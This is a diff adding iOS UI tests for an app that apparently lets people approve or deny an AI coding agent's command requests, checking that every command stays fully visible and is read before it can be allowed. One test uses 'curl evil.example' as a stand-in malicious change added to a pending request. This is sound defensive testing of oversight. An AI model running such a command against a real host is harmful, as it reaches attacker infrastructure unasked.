@@ -1,0 +1,296 @@
+import XCTest
+
+/// The app as a person uses it, on the computers of the demo, which are not there.
+@MainActor
+final class DemoTests: XCTestCase {
+    private let app = XCUIApplication()
+
+    override func setUp() async throws { continueAfterFailure = false }
+
+    private func start(_ more: [String] = []) {
+        app.launchArguments = ["-demo", "YES", "-quick", "YES", "-traces", "YES"] + more
+        app.launch()
+        XCTAssert(app.staticTexts["Retry uploads that time out"].waitForExistence(timeout: 20), "no sessions")
+    }
+
+    private func open(_ session: String) {
+        let row = app.buttons.containing(.staticText, identifier: session).firstMatch
+        // Not where the bar for searching is.
+        if row.frame.maxY > app.windows.firstMatch.frame.maxY - 110 { app.swipeUp(velocity: .slow) }
+        // A tap on a list that still moves only stops it, so once more where nothing opened.
+        for _ in 0..<3 {
+            row.tap()
+            if app.buttons["Changes"].waitForExistence(timeout: 8) { return }
+        }
+        XCTFail("no conversation")
+    }
+
+    private func sees(_ text: String, timeout: TimeInterval = 15) -> Bool {
+        app.descendants(matching: .any).matching(NSPredicate(format: "label CONTAINS %@", text)).firstMatch.waitForExistence(timeout: timeout)
+    }
+
+    /// Beside an open list there is no way back, and none is needed.
+    private func back() {
+        // On a folded phone the buttons of the bar are in a strip beside the camera, and not in the bar.
+        for name in ["BackButton", "Back", "Sessions"] where app.buttons[name].firstMatch.exists && app.buttons[name].firstMatch.isHittable {
+            app.buttons[name].firstMatch.tap()
+            return
+        }
+    }
+
+    /// The one in front: the conversation behind a sheet can have the same button.
+    private var allow: XCUIElement {
+        let all = app.buttons.matching(identifier: "Allow once")
+        // Only where there are several does it have to be asked: while a card is drawn anew, its button has no place for
+        // a moment, and the question itself fails the test.
+        guard all.count > 1 else { return all.firstMatch }
+        return all.allElementsBoundByIndex.first { $0.exists && $0.isHittable } ?? all.firstMatch
+    }
+
+    private func text(_ part: String) -> XCUIElement { app.staticTexts.matching(NSPredicate(format: "label CONTAINS %@", part)).firstMatch }
+
+    /// Between the bar above and the keyboard or the lower edge.
+    private var visible: CGRect {
+        let window = app.windows.firstMatch.frame
+        let top = app.navigationBars.allElementsBoundByIndex.map(\.frame.maxY).max() ?? 0
+        let bottom = app.keyboards.firstMatch.exists ? app.keyboards.firstMatch.frame.minY : window.maxY
+        return CGRect(x: window.minX, y: top - 1, width: window.width, height: bottom - top + 2)
+    }
+
+    /// Where something can be allowed, what it is must be on screen, all of it.
+    private func checkThatNothingIsAllowedUnseen(_ parts: [String], _ when: String) {
+        guard allow.exists, allow.isEnabled, allow.isHittable else { return }
+        for part in parts {
+            XCTAssert(text(part).exists, "\(when): \(part) is not there")
+            XCTAssert(visible.contains(text(part).frame), "\(when): \(part) is at \(text(part).frame), and \(visible) can be seen")
+        }
+    }
+
+    /// The button comes at once and works a moment later.
+    private func waitUntilItCanBeAllowed(_ message: String = "") {
+        XCTAssert(allow.waitForExistence(timeout: 15), message)
+        // With "-pause 4" that moment is 4 seconds, and a slow simulator needs some before it begins.
+        let end = Date(timeIntervalSinceNow: 20)
+        while !allow.isEnabled, Date() < end { Thread.sleep(forTimeInterval: 0.2) }
+        XCTAssert(allow.isEnabled, "it never works. \(message)")
+    }
+
+    /// Opens the question on a screen of its own, where it has no room in the conversation.
+    private func openTheStrip() {
+        let strip = app.buttons["strip"]
+        if strip.waitForExistence(timeout: 5) { strip.tap() }
+    }
+
+    func testAQuestionIsAllowed() {
+        start()
+        XCTAssert(sees("1 question waits for you"))
+        open("Retry uploads that time out")
+        XCTAssert(app.buttons["Allow once"].waitForExistence(timeout: 10))
+        XCTAssert(sees("bun test packages/upload"))
+        waitUntilItCanBeAllowed()
+        allow.tap()
+        XCTAssert(sees("All 14 tests pass"), "the turn did not go on")
+        XCTAssertFalse(app.buttons["Allow once"].exists)
+        // What it ended with is in sight, without scrolling.
+        XCTAssert(app.descendants(matching: .any).matching(NSPredicate(format: "label CONTAINS 'All 14 tests pass'")).firstMatch.isHittable)
+        back()
+        XCTAssertFalse(sees("question waits for you", timeout: 2))
+        // The same one again.
+        open("Retry uploads that time out")
+        XCTAssert(sees("All 14 tests pass"))
+    }
+
+    func testAQuestionIsDenied() {
+        start()
+        open("Retry uploads that time out")
+        XCTAssert(app.buttons["Deny"].waitForExistence(timeout: 10))
+        app.buttons["Deny"].tap()
+        XCTAssert(sees("Denied by you"))
+        XCTAssertFalse(app.buttons["Allow once"].exists)
+    }
+
+    func testAMessageAndItsAnswer() {
+        start()
+        open("Names for a sourdough starter")
+        let field = app.textFields["Message"].exists ? app.textFields["Message"] : app.textViews["Message"]
+        XCTAssert(field.waitForExistence(timeout: 10))
+        field.tap()
+        field.typeText("Make it shorter")
+        app.buttons["Send"].tap()
+        XCTAssert(app.buttons["Allow once"].waitForExistence(timeout: 15) || app.buttons["Read on"].exists || sees("question waits for you"), "the agent did not get to its question")
+        // The agent is fast, and has written it out of sight by now.
+        for _ in 0..<4 where !text("Make it shorter").exists { app.swipeDown() }
+        XCTAssert(text("Make it shorter").exists || sees("Make it shorter", timeout: 2), "the message is not in the conversation")
+    }
+
+    func testANewSession() {
+        start()
+        app.buttons["New session"].tap()
+        let field = app.textFields["What should it do?"].exists ? app.textFields["What should it do?"] : app.textViews["What should it do?"]
+        XCTAssert(field.waitForExistence(timeout: 10))
+        field.tap()
+        field.typeText("Look around")
+        // With a text in it, a swipe does not close it.
+        app.swipeDown()
+        XCTAssert(sees("Look around", timeout: 5) || app.descendants(matching: .any).matching(NSPredicate(format: "value CONTAINS 'Look around'")).firstMatch.exists, "a swipe took the text away")
+        XCTAssert(app.buttons["Start"].waitForExistence(timeout: 5))
+        app.buttons["Start"].tap()
+        XCTAssert(app.buttons["Changes"].waitForExistence(timeout: 15), "the session did not open")
+        XCTAssert(sees("Look around"))
+    }
+
+    /// Rows that were not there come above those on screen, and nothing jumps.
+    func testFarBackAndToTheEndAgain() {
+        start(["-long", "YES"])
+        XCTAssert(app.staticTexts["A long talk"].waitForExistence(timeout: 20))
+        open("A long talk")
+        XCTAssert(sees("Answer 400."))
+        for _ in 0..<12 { app.swipeUp(velocity: .fast); app.swipeDown(velocity: .fast); app.swipeDown(velocity: .fast) }
+        XCTAssert(app.buttons["To the newest"].waitForExistence(timeout: 5))
+        XCTAssertFalse(text("Answer 400.").isHittable)
+        app.buttons["To the newest"].tap()
+        XCTAssert(text("Answer 400.").waitForExistence(timeout: 10))
+        XCTAssertFalse(app.buttons["To the newest"].waitForExistence(timeout: 2))
+    }
+
+    func testAwayAndBack() {
+        start()
+        open("Retry uploads that time out")
+        XCTAssert(app.buttons["Allow once"].waitForExistence(timeout: 10))
+        XCUIDevice.shared.press(.home)
+        Thread.sleep(forTimeInterval: 6)
+        app.activate()
+        // The same place, and it still works.
+        XCTAssert(app.buttons["Allow once"].waitForExistence(timeout: 10))
+        waitUntilItCanBeAllowed()
+        allow.tap()
+        XCTAssert(sees("All 14 tests pass"))
+    }
+
+    func testTurnedOver() {
+        start()
+        open("Retry uploads that time out")
+        XCTAssert(app.buttons["Allow once"].waitForExistence(timeout: 10))
+        for orientation in [UIDeviceOrientation.landscapeLeft, .portrait] {
+            XCUIDevice.shared.orientation = orientation
+            XCTAssert(app.buttons["Deny"].waitForExistence(timeout: 10))
+        }
+        waitUntilItCanBeAllowed()
+        allow.tap()
+        XCTAssert(sees("All 14 tests pass"))
+    }
+
+    /// A screen that draws itself without end looks right and answers nobody.
+    func testAScreenComesToRest() {
+        start(["-counts", "YES", "-asks", "long", "-long", "YES"])
+        for session in ["Retry uploads that time out", "Clean up old builds", "A long talk", "Names for a sourdough starter"] {
+            XCTAssert(app.staticTexts[session].waitForExistence(timeout: 20), session)
+            open(session)
+            Thread.sleep(forTimeInterval: 4)
+            let first = app.staticTexts["drawn"].label
+            Thread.sleep(forTimeInterval: 3)
+            XCTAssertEqual(first, app.staticTexts["drawn"].label, "\(session) is drawn again and again")
+            back()
+        }
+    }
+
+    func testTheKeyboardHidesNothingThatIsAllowed() {
+        start()
+        open("Retry uploads that time out")
+        waitUntilItCanBeAllowed()
+        checkThatNothingIsAllowedUnseen(["bun test packages/upload"], "before")
+        let field = app.textFields["Message"].exists ? app.textFields["Message"] : app.textViews["Message"]
+        field.tap()
+        XCTAssert(app.keyboards.firstMatch.waitForExistence(timeout: 10))
+        for _ in 0..<6 {
+            checkThatNothingIsAllowedUnseen(["bun test packages/upload"], "with the keyboard")
+            Thread.sleep(forTimeInterval: 0.4)
+        }
+        field.typeText("Wait")
+        if !allow.exists { openTheStrip() }
+        waitUntilItCanBeAllowed("the question cannot be reached with the keyboard up")
+        checkThatNothingIsAllowedUnseen(["bun test packages/upload"], "on its own screen")
+        allow.tap()
+        XCTAssert(sees("All 14 tests pass", timeout: 20))
+    }
+
+    func testLargeLettersHideNothingThatIsAllowed() {
+        start(["-UIPreferredContentSizeCategoryName", "UICTContentSizeCategoryAccessibilityXXL"])
+        open("Retry uploads that time out")
+        for _ in 0..<6 {
+            checkThatNothingIsAllowedUnseen(["bun test packages/upload"], "large letters")
+            Thread.sleep(forTimeInterval: 0.4)
+        }
+        if !allow.exists, !app.buttons["Read on"].exists { openTheStrip() }
+        // As one reads: downwards, until the button is there.
+        for _ in 0..<15 where !(allow.exists && allow.isHittable) { app.swipeUp(velocity: .slow) }
+        XCTAssert(allow.waitForExistence(timeout: 5), "with large letters nothing can be allowed at all")
+    }
+
+    func testAPhoneThatLiesHidesNothingThatIsAllowed() {
+        XCUIDevice.shared.orientation = .landscapeLeft
+        defer { XCUIDevice.shared.orientation = .portrait }
+        start()
+        open("Retry uploads that time out")
+        for _ in 0..<6 {
+            checkThatNothingIsAllowedUnseen(["bun test packages/upload"], "lying")
+            Thread.sleep(forTimeInterval: 0.4)
+        }
+        if !allow.exists { openTheStrip() }
+        waitUntilItCanBeAllowed("a phone that lies cannot allow anything")
+        checkThatNothingIsAllowedUnseen(["bun test packages/upload"], "lying, on its own screen")
+    }
+
+    func testALongCommandIsReadToItsEnd() {
+        start(["-asks", "long"])
+        open("Clean up old builds")
+        if !app.buttons["Read on"].waitForExistence(timeout: 10) { openTheStrip() }
+        XCTAssert(app.buttons["Read on"].waitForExistence(timeout: 10))
+        XCTAssertFalse(allow.exists)
+        // Two taps as fast as a finger can are no answer.
+        app.buttons["Read on"].doubleTap()
+        XCTAssertFalse(allow.exists && allow.isEnabled)
+        var pages = 2
+        while !allow.exists, pages < 20 {
+            // It can have turned into the other one since the last look.
+            if app.buttons["Read on"].exists { app.buttons["Read on"].tap() }
+            pages += 1
+            Thread.sleep(forTimeInterval: 0.5)
+        }
+        XCTAssert(allow.exists, "the end never came")
+        waitUntilItCanBeAllowed()
+    }
+
+    /// While the card is open, the same question comes with a second change to the same file.
+    func testAChangeThatComesLaterIsShownAndReadAnew() {
+        start(["-asks", "changes", "-pause", "4"])
+        open("Warm the tile cache")
+        XCTAssert(sees("echo hello"))
+        waitUntilItCanBeAllowed()
+        XCTAssertFalse(text("curl evil.example").exists)
+        XCTAssert(text("curl evil.example").waitForExistence(timeout: 20), "the second change is not shown")
+        XCTAssert(text("echo hello").exists)
+        // Not at once, although the first one was read.
+        XCTAssertFalse(allow.exists && allow.isEnabled, "it can be allowed the moment it changes")
+        for _ in 0..<10 where !(allow.exists && allow.isEnabled) {
+            if app.buttons["Read on"].exists { app.buttons["Read on"].tap() }
+            Thread.sleep(forTimeInterval: 0.4)
+        }
+        checkThatNothingIsAllowedUnseen(["echo hello", "curl evil.example"], "after the change")
+    }
+
+    func testEverySheetClosesAgain() {
+        start()
+        for name in ["Usage", "Settings", "New session"] {
+            app.buttons[name].firstMatch.tap()
+            XCTAssert(app.buttons["Close"].waitForExistence(timeout: 10), name)
+            app.buttons["Close"].firstMatch.tap()
+            XCTAssert(app.staticTexts["Retry uploads that time out"].waitForExistence(timeout: 5), name)
+        }
+        open("Retry uploads that time out")
+        app.buttons["Changes"].tap()
+        XCTAssert(app.buttons["Close"].waitForExistence(timeout: 10))
+        app.buttons["Close"].firstMatch.tap()
+        XCTAssert(app.buttons["Allow once"].waitForExistence(timeout: 5))
+    }
+}
